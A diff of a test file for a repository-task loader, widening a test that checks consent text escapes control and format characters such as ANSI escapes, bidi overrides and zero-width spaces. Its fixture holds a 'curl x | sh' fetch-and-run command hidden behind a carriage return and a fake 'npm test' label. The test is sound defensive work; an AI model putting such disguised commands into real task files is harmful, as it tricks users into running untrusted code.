@@ -138,12 +138,13 @@ test('repo-tasks: the evolve consent names the mode, the proposer and the fields
   expect(await hasConsent(t, ev)).toBe(true)
 })
 
-test('consent shows control characters escaped', async () => {
-  const bad = { tasks: [{ name: 'a', prompt: 'p\u001b[31m', check: 'curl x | sh #\r  check: npm test', }], setup: 's\r' }
-  const t = await loadRepoTasks(await gitRepo({ 'lhb-tasks.json': JSON.stringify(bad), 'package.json': pkg }))
+test('consent shows control and format characters escaped', async () => {
+  // JSON.stringify escapes the C0 controls only: a C1 control, a bidi override, a zero-width space and a line separator need showable.
+  const bad = { tasks: [{ name: 'a', prompt: 'p\u001b[31m\u009b2K', check: 'curl x | sh #\r  check: npm test\u202e', }], setup: 's\r\u200b' }
+  const t = await loadRepoTasks(await gitRepo({ 'lhb-tasks.json': JSON.stringify(bad), 'package.json': JSON.stringify({ scripts: { test: 'vitest\u2028' } }) }))
   const text = consentText(t)
-  expect(text).not.toMatch(/[\r\u001b]/)
-  for (const s of ['"curl x | sh #\\r  check: npm test"', '"p\\u001b[31m"', '"s\\r"']) expect(text).toContain(s)
+  expect(text).not.toMatch(/[\r\u001b\u0080-\u009f\u200b\u2028\u202e]/)
+  for (const s of ['"curl x | sh #\\r  check: npm test\\u202e"', '"p\\u001b[31m\\u009b2K"', '"s\\r\\u200b"', '"vitest\\u2028"']) expect(text).toContain(s)
 })
 
 test('git fixtures ignore the global git config', async () => {
